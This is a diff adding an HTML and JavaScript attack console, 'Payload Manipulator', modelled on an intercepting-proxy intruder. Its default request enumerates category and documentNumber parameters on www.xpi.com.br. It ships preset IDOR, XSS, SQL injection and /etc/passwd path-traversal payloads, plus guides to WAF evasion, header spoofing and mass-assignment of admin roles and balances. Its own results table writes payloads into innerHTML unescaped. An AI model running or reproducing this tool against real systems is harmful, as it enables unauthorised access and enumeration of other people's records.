@@ -1,0 +1,280 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8"><title>Manipulator - With Tricks</title>
+<style>body{font-family:monospace;background:#f8fafc;padding:12px} button{cursor:pointer;border:3px solid black;font-weight:900} textarea{border:3px solid black} .tabBtnActive{background:#fde68a!important} .trickCard{background:white;border:2px solid black;border-radius:10px;padding:10px;margin-top:8px}</style>
+</head><body>
+
+<div style="background:#fde68a;border:3px solid black;border-radius:12px;padding:12px;margin-bottom:12px;">
+<b>HOW TO USE THIS SCREEN:</b> <span style="font-size:11px">1. Left: Request with §teste§ = what you manipulate | 2. Right: Payload list replaces it | 3. START ATTACK | 4. Check Length diff | Use TRICKS tab for encoding</span>
+</div>
+
+<div style="background:linear-gradient(135deg,#1e1b4b,#7c3aed);color:white;border-radius:14px;padding:14px;display:flex;justify-content:space-between;align-items:center;margin-bottom:12px;flex-wrap:wrap;gap:8px;">
+<div><h1 style="font-weight:900;font-size:16px;">Payload Manipulator - INTRUDER + MANIPULATION TRICKS</h1></div>
+<div style="display:flex;gap:6px;">
+<button id="tabBtnIntruder" class="tabBtnActive" style="padding:10px 16px;border-radius:999px;">INTRUDER</button>
+<button id="tabBtnTricks" style="background:white;color:black;padding:10px 16px;border-radius:999px;">MANIPULATION TRICKS</button>
+</div>
+</div>
+
+<!-- INTRUDER TAB -->
+<div id="tab-intruder">
+<div style="display:grid;grid-template-columns:1.2fr 340px;gap:12px;">
+<div>
+<div style="background:white;border:3px solid black;border-radius:12px;padding:12px;">
+<b>1. Request</b>
+<button id="btnAdd" style="background:black;color:white;padding:8px 14px;border-radius:8px;margin-left:10px;">+ Add §</button>
+<button id="btnClear" style="background:#eee;padding:8px 14px;border-radius:8px;">Clear §</button>
+<br><br>
+<textarea id="rawRequest" style="width:100%;height:280px;background:#0f172a;color:#a7f3d0;padding:10px;font-size:11px;">GET /?category=§teste§&documentNumber=§123456§ HTTP/1.1
+Host: www.xpi.com.br
+User-Agent: Mozilla/5.0
+</textarea>
+<br><br>
+<select id="attackType" style="padding:8px;border:3px solid black;font-weight:900;">
+<option value="sniper">Sniper - 1 at a time (IDOR)</option>
+<option value="battering_ram">Battering Ram - Same in all §</option>
+</select>
+<button id="attackBtn" style="background:#dc2626;color:white;padding:12px 24px;border-radius:999px;font-size:14px;margin-left:10px;">START ATTACK</button>
+<div id="status" style="margin-top:8px;font-size:11px;font-weight:900;color:green;">Ready</div>
+</div>
+<div style="background:white;border:3px solid black;border-radius:12px;padding:12px;margin-top:12px;">
+<b>Results - <span id="resultCount">0 reqs</span> | Baseline: <span id="baselineInfo">-</span></b>
+<div style="max-height:400px;overflow:auto;border:2px solid black;border-radius:8px;margin-top:8px;">
+<table style="width:100%;font-size:11px;border-collapse:collapse;"><thead style="background:black;color:white;"><tr><th>#</th><th>Payload</th><th>Status</th><th>Length</th><th>Reason</th><th>View</th></tr></thead><tbody id="resultsTable"><tr><td colspan="6" style="padding:20px;text-align:center;">Click START ATTACK</td></tr></tbody></table>
+</div>
+</div>
+</div>
+<div>
+<div style="background:#fef3c7;border:3px solid black;border-radius:12px;padding:12px;">
+<b>2. Payloads - Count: <span id="count0">11</span></b><br>
+<span style="font-size:10px">This REPLACES §teste§</span><br><br>
+<textarea id="payloadList0" style="width:100%;height:150px;font-size:11px;padding:6px;">1
+2
+3
+4
+5
+100
+101
+1000
+admin
+teste
+xpi
+</textarea><br><br>
+<textarea id="payloadList1" style="width:100%;height:60px;font-size:11px;padding:6px;">123456
+123457
+admin
+</textarea><br><br>
+<button id="btnIdor" style="background:#dbeafe;padding:8px;border-radius:8px;width:48%;">IDOR</button>
+<button id="btnXss" style="background:#fecaca;padding:8px;border-radius:8px;width:48%;">XSS</button>
+<button id="btnSqli" style="background:#fee2e2;padding:8px;border-radius:8px;width:48%;margin-top:4px;">SQLi</button>
+<button id="btnLfi" style="background:#e0e7ff;padding:8px;border-radius:8px;width:48%;margin-top:4px;">LFI</button>
+<br><br><input id="optGrep" placeholder="Grep: Bem-vindo" style="width:100%;padding:6px;border:2px solid black;border-radius:6px;">
+</div>
+</div>
+</div>
+</div>
+
+<!-- TRICKS TAB -->
+<div id="tab-tricks" style="display:none;">
+<div style="display:grid;grid-template-columns:220px 1fr;gap:12px;">
+<div style="background:white;border:3px solid black;border-radius:12px;padding:12px;">
+<b>MANIPULATION TRICKS</b><br><br>
+<button class="trickSelect tabBtnActive" data-trick="encoding" style="width:100%;text-align:left;padding:10px;border-radius:8px;margin-top:4px;background:#fde68a;">Encoding Tools</button>
+<button class="trickSelect" data-trick="idor" style="width:100%;text-align:left;padding:10px;border-radius:8px;margin-top:4px;background:white;">IDOR Tricks</button>
+<button class="trickSelect" data-trick="xss" style="width:100%;text-align:left;padding:10px;border-radius:8px;margin-top:4px;background:white;">XSS Tricks</button>
+<button class="trickSelect" data-trick="bypass" style="width:100%;text-align:left;padding:10px;border-radius:8px;margin-top:4px;background:white;">Bypass Tricks</button>
+<button class="trickSelect" data-trick="params" style="width:100%;text-align:left;padding:10px;border-radius:8px;margin-top:4px;background:white;">Param Tricks</button>
+</div>
+<div style="background:white;border:3px solid black;border-radius:12px;padding:14px;">
+
+<!-- ENCODING TOOLS -->
+<div id="trick-encoding">
+<h2 style="font-weight:900;">Encoding Tools - Manipulate into Different Encodings</h2>
+<p style="font-size:11px;margin-top:6px;">Use this to bypass filters: try URL encode, Base64, HTML entity if direct payload blocked</p>
+
+<div style="display:grid;grid-template-columns:1fr 1fr;gap:12px;margin-top:12px;">
+<div style="border:2px solid black;border-radius:10px;padding:10px;">
+<b style="font-size:11px;">Input - What you want to encode</b><br>
+<textarea id="encInput" style="width:100%;height:100px;font-size:11px;padding:6px;margin-top:6px;">test payload</textarea><br><br>
+<div style="display:grid;grid-template-columns:1fr 1fr;gap:4px;">
+<button id="btnUrl" style="padding:8px;border-radius:6px;background:#f3f4f6;font-size:10px;">URL Encode</button>
+<button id="btnDoubleUrl" style="padding:8px;border-radius:6px;background:#f3f4f6;font-size:10px;">Double URL</button>
+<button id="btnB64" style="padding:8px;border-radius:6px;background:#f3f4f6;font-size:10px;">Base64</button>
+<button id="btnHtml" style="padding:8px;border-radius:6px;background:#f3f4f6;font-size:10px;">HTML Entity</button>
+<button id="btnHex" style="padding:8px;border-radius:6px;background:#f3f4f6;font-size:10px;">Hex</button>
+<button id="btnUnicode" style="padding:8px;border-radius:6px;background:#f3f4f6;font-size:10px;">Unicode</button>
+<button id="btnLower" style="padding:8px;border-radius:6px;background:#f3f4f6;font-size:10px;">Lowercase</button>
+<button id="btnUpper" style="padding:8px;border-radius:6px;background:#f3f4f6;font-size:10px;">Uppercase</button>
+</div>
+</div>
+<div style="border:2px solid black;border-radius:10px;padding:10px;background:#0f172a;color:#86efac;">
+<b style="font-size:11px;color:white;">Output - Encoded (copy to Intruder)</b><br>
+<pre id="encOutput" style="font-size:11px;white-space:pre-wrap;min-height:100px;margin-top:6px;background:#1e293b;padding:8px;border-radius:6px;"></pre><br>
+<button id="btnCopyEnc" style="background:#fde68a;color:black;padding:8px 14px;border-radius:8px;width:100%;">Copy Output to Payload Set 1 and Go to Intruder</button>
+<div style="font-size:10px;color:#94a3b8;margin-top:8px;">Example: test becomes %74%65%73%74 in URL encode - useful when WAF blocks raw payload</div>
+</div>
+</div>
+
+<div class="trickCard">
+<b>How to use Encoding on THIS screen:</b><br>
+<span style="font-size:11px;line-height:1.6;">
+1. Type your payload in left Input box: e.g. <b>admin</b> or <b>alert(1)</b><br>
+2. Click <b>URL Encode</b> - it becomes <b>%61%64%6D%69%6E</b><br>
+3. Click Copy to Intruder - it goes to right side payload list<br>
+4. START ATTACK - tests if server decodes it and accepts it<br>
+5. If blocked, try Double URL or Base64 - sometimes filter misses encoded version
+</span>
+</div>
+</div>
+
+<!-- IDOR TRICKS -->
+<div id="trick-idor" style="display:none;">
+<h2 style="font-weight:900;">IDOR Manipulation Tricks</h2>
+<div class="trickCard">
+<b>For your category=§teste§ on THIS screen:</b><br>
+<span style="font-size:11px;line-height:1.7;">
+<b>1. Direct enumeration:</b> 1,2,3,4,5 - test sequential IDs - payloads: 1 to 1000<br>
+<b>2. Add leading zeros:</b> 0001, 0002, 001 - some APIs treat differently<br>
+<b>3. Negative/Zero:</b> 0, -1, -100 - check for errors that leak data<br>
+<b>4. Large numbers:</b> 999999, 1000000 - test IDOR to other tenants<br>
+<b>5. Param pollution:</b> category=1&category=2 - second may overwrite first - mark second §<br>
+<b>6. Extra params:</b> Add &role=admin&is_admin=true then mark admin with §<br>
+</span><br>
+<button id="btnLoadIdorFull" style="background:black;color:white;padding:10px 16px;border-radius:8px;">Load IDOR payloads to Intruder</button>
+</div>
+</div>
+
+<!-- XSS TRICKS -->
+<div id="trick-xss" style="display:none;">
+<h2 style="font-weight:900;">XSS Manipulation Tricks - For innerHTML sink you found</h2>
+<div class="trickCard">
+<b>Your case: innerHTML + Missing CSP = can manipulate with encoding</b><br>
+<span style="font-size:11px;line-height:1.7;">
+<b>1. Basic that works with innerHTML:</b> img src x onerror alert<br>
+<b>2. If &lt; &gt; blocked, use encoding:</b> Use Encoding Tools tab -> HTML Entity<br>
+<b>3. Try:</b> svg onload, iframe src javascript<br>
+<b>4. WAF bypass:</b> Mix case, add spaces: &lt;ImG sRc=x OnErRoR=alert(1)&gt;<br>
+</span><br>
+<button id="btnLoadXssFull" style="background:black;color:white;padding:10px 16px;border-radius:8px;">Load XSS payloads to Intruder</button>
+</div>
+</div>
+
+<!-- BYPASS -->
+<div id="trick-bypass" style="display:none;">
+<h2 style="font-weight:900;">Bypass Tricks - When payload blocked</h2>
+<div class="trickCard">
+<span style="font-size:11px;line-height:1.7;">
+<b>1. Case bypass:</b> Admin, ADMIN, AdMiN<br>
+<b>2. Path bypass:</b> //admin, /admin/., /admin%2f., /%2e/admin<br>
+<b>3. Method bypass:</b> Change GET to POST, add X-Original-URL header<br>
+<b>4. IP bypass:</b> Add header X-Forwarded-For: 127.0.0.1<br>
+<b>5. Encoding bypass:</b> URL encode blocked chars - use Encoding Tools tab<br>
+</span>
+</div>
+</div>
+
+<!-- PARAM TRICKS -->
+<div id="trick-params" style="display:none;">
+<h2 style="font-weight:900;">Parameter Manipulation Techniques</h2>
+<div class="trickCard">
+<span style="font-size:11px;line-height:1.7;">
+<b>1. JSON manipulation:</b> {"id":123} -> {"id":123,"role":"admin"} - add fields<br>
+<b>2. Array manipulation:</b> ?id=1 -> ?id[]=1&id[]=2<br>
+<b>3. Type juggling:</b> ?id=123 -> ?id=true, ?id="123"<br>
+<b>4. Extra params in POST:</b> Add &balance=99999 in body<br>
+<b>5. For THIS screen:</b> Try category=teste as category[]=teste<br>
+</span>
+</div>
+</div>
+
+</div>
+</div>
+</div>
+
+<div id="respModal" style="display:none;position:fixed;inset:0;background:rgba(0,0,0,0.9);z-index:9999;padding:20px;">
+<div style="background:white;border-radius:12px;padding:14px;max-width:1000px;margin:auto;border:4px solid black;">
+<div style="display:flex;justify-content:space-between;"><h3 id="modalTitle">Response</h3><button id="btnClose" style="background:black;color:white;padding:6px 12px;border-radius:999px;">X</button></div>
+<pre id="modalBody" style="background:#0f172a;color:#86efac;padding:12px;border-radius:8px;font-size:11px;white-space:pre-wrap;max-height:70vh;overflow:auto;margin-top:10px;"></pre>
+</div>
+</div>
+
+</div>
+
+<script>
+document.addEventListener('DOMContentLoaded', function(){
+  var $ = function(id){return document.getElementById(id);};
+  function updateCount(){ var c = $('payloadList0').value.split('\n').filter(function(l){return l.trim()!=='';}).length; $('count0').textContent=c; }
+  
+  $('tabBtnIntruder').addEventListener('click', function(){ $('tab-intruder').style.display='block'; $('tab-tricks').style.display='none'; this.classList.add('tabBtnActive'); $('tabBtnTricks').classList.remove('tabBtnActive'); });
+  $('tabBtnTricks').addEventListener('click', function(){ $('tab-intruder').style.display='none'; $('tab-tricks').style.display='block'; this.classList.add('tabBtnActive'); $('tabBtnIntruder').classList.remove('tabBtnActive'); });
+  
+  document.querySelectorAll('.trickSelect').forEach(function(btn){
+    btn.addEventListener('click', function(){
+      var trick = this.getAttribute('data-trick');
+      document.querySelectorAll('.trickSelect').forEach(function(b){b.classList.remove('tabBtnActive'); b.style.background='white';});
+      this.classList.add('tabBtnActive'); this.style.background='#fde68a';
+      $('trick-encoding').style.display = trick==='encoding'?'block':'none';
+      $('trick-idor').style.display = trick==='idor'?'block':'none';
+      $('trick-xss').style.display = trick==='xss'?'block':'none';
+      $('trick-bypass').style.display = trick==='bypass'?'block':'none';
+      $('trick-params').style.display = trick==='params'?'block':'none';
+    });
+  });
+  
+  $('btnAdd').addEventListener('click', function(){ var s=$('rawRequest').selectionStart,e=$('rawRequest').selectionEnd; if(s===e){alert('Select text first');return;} var t=$('rawRequest').value; $('rawRequest').value=t.substring(0,s)+'§'+t.substring(s,e)+'§'+t.substring(e); });
+  $('btnClear').addEventListener('click', function(){ $('rawRequest').value=$('rawRequest').value.replace(/§/g,''); });
+  $('btnIdor').addEventListener('click', function(){ $('payloadList0').value='1\n2\n3\n4\n5\n10\n100\n101\n1000\nadmin'; updateCount(); });
+  $('btnXss').addEventListener('click', function(){ $('payloadList0').value='img src x onerror alert 1\nsvg onload alert 1'; updateCount(); });
+  $('btnSqli').addEventListener('click', function(){ $('payloadList0').value="'\n' OR '1'='1"; updateCount(); });
+  $('btnLfi').addEventListener('click', function(){ $('payloadList0').value='../../../../etc/passwd\n/etc/passwd'; updateCount(); });
+  $('btnClose').addEventListener('click', function(){ $('respModal').style.display='none'; });
+  
+  // Encoding functions - NO backticks
+  function doEncode(type){
+    var inp = $('encInput').value;
+    var out = '';
+    try{
+      if(type==='url'){ out = encodeURIComponent(inp); }
+      else if(type==='double'){ out = encodeURIComponent(encodeURIComponent(inp)); }
+      else if(type==='b64'){ out = btoa(inp); }
+      else if(type==='html'){ out = inp.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;'); }
+      else if(type==='hex'){ out = ''; for(var i=0;i<inp.length;i++){ out += '%' + inp.charCodeAt(i).toString(16); } }
+      else if(type==='unicode'){ out = ''; for(var i=0;i<inp.length;i++){ out += '\\u' + ('0000' + inp.charCodeAt(i).toString(16)).slice(-4); } }
+      else if(type==='lower'){ out = inp.toLowerCase(); }
+      else if(type==='upper'){ out = inp.toUpperCase(); }
+    }catch(e){ out = 'Error: ' + e.message; }
+    $('encOutput').textContent = out;
+  }
+  
+  $('btnUrl').addEventListener('click', function(){ doEncode('url'); });
+  $('btnDoubleUrl').addEventListener('click', function(){ doEncode('double'); });
+  $('btnB64').addEventListener('click', function(){ doEncode('b64'); });
+  $('btnHtml').addEventListener('click', function(){ doEncode('html'); });
+  $('btnHex').addEventListener('click', function(){ doEncode('hex'); });
+  $('btnUnicode').addEventListener('click', function(){ doEncode('unicode'); });
+  $('btnLower').addEventListener('click', function(){ doEncode('lower'); });
+  $('btnUpper').addEventListener('click', function(){ doEncode('upper'); });
+  
+  $('btnCopyEnc').addEventListener('click', function(){
+    var out = $('encOutput').textContent;
+    if(out){ $('payloadList0').value = out; updateCount(); $('tab-intruder').style.display='block'; $('tab-tricks').style.display='none'; $('tabBtnIntruder').classList.add('tabBtnActive'); $('tabBtnTricks').classList.remove('tabBtnActive'); $('status').textContent='Copied encoded payload to Intruder - Count ' + $('count0').textContent; }
+  });
+  
+  $('btnLoadIdorFull').addEventListener('click', function(){ $('payloadList0').value='1\n2\n3\n4\n5\n0\n-1\n0001\n001\n999999\nadmin\ntest\n1\n2'; updateCount(); $('tab-intruder').style.display='block'; $('tab-tricks').style.display='none'; $('tabBtnIntruder').classList.add('tabBtnActive'); $('tabBtnTricks').classList.remove('tabBtnActive'); });
+  $('btnLoadXssFull').addEventListener('click', function(){ $('payloadList0').value='img src x onerror alert 1\nsvg onload alert 1\niframe src javascript alert 1'; updateCount(); $('tab-intruder').style.display='block'; $('tab-tricks').style.display='none'; $('tabBtnIntruder').classList.add('tabBtnActive'); $('tabBtnTricks').classList.remove('tabBtnActive'); });
+  
+  $('attackBtn').addEventListener('click', function(){
+    var raw=$('rawRequest').value;
+    if(raw.indexOf('§')===-1){alert('No § markers!');return;}
+    var p0=$('payloadList0').value.split('\n').map(function(s){return s.trim();}).filter(function(b){return b!=='';});
+    var p1=$('payloadList1').value.split('\n').map(function(s){return s.trim();}).filter(function(b){return b!=='';});
+    var payloads=[p0]; if(p1.length>0) payloads.push(p1);
+    var btn=this; btn.textContent='ATTACKING...'; btn.disabled=true; $('status').textContent='Attacking...';
+    var xhr=new XMLHttpRequest(); xhr.open('POST','/manipulator/api/attack/',true); xhr.setRequestHeader('Content-Type','application/json'); var csrf=(document.cookie.match(/csrftoken=([^;]+)/)||[])[1]||''; xhr.setRequestHeader('X-CSRFToken',csrf);
+    xhr.onreadystatechange=function(){ if(xhr.readyState===4){ btn.textContent='START ATTACK'; btn.disabled=false; if(xhr.status===200){ try{ var data=JSON.parse(xhr.responseText); $('resultCount').textContent=data.total_requests+' reqs'; $('baselineInfo').textContent=data.baseline.status+' / '+data.baseline.length+' bytes'; $('status').textContent='Done! '+data.results.length+' results'; var tbody=$('resultsTable'); var html=''; for(var i=0;i<data.results.length;i++){ var r=data.results[i]; var bg=r.interesting?'#fef3c7':'white'; var diff=r.baseline_diff>0?'(+'+r.baseline_diff+')':r.baseline_diff<0?'('+r.baseline_diff+')':''; html+='<tr style="background:'+bg+';border-bottom:1px solid #eee;"><td style="padding:6px;">'+(i+1)+'</td><td style="padding:6px;max-width:150px;overflow:hidden;text-overflow:ellipsis;white-space:nowrap;" title="'+r.payload_str+'">'+r.payload_str+'</td><td style="padding:6px;text-align:center;">'+r.status+'</td><td style="padding:6px;text-align:center;"><b>'+r.length+'</b> '+diff+'</td><td style="padding:6px;font-size:10px;">'+(r.reason||'')+'</td><td style="padding:6px;"><button class="viewBtn" data-idx="'+i+'" style="background:black;color:white;padding:4px 8px;border-radius:6px;">View</button></td></tr>'; } tbody.innerHTML=html; window._results=data.results; var vbtns=tbody.querySelectorAll('.viewBtn'); for(var j=0;j<vbtns.length;j++){ vbtns[j].addEventListener('click', function(){ var idx=parseInt(this.getAttribute('data-idx')); var r=window._results[idx]; $('modalTitle').textContent=r.payload_str+' - '+r.status; $('modalBody').textContent=r.body_preview; $('respModal').style.display='block'; }); } }catch(e){ alert('Parse error '+e.message); } }else{ alert('Failed '+xhr.status); } } }; xhr.send(JSON.stringify({raw_request:raw,attack_type:$('attackType').value,payload_lists:payloads,options:{grep_match:$('optGrep').value}}));
+  });
+  
+  $('payloadList0').addEventListener('input', updateCount);
+  updateCount();
+});
+</script>
+</body></html>
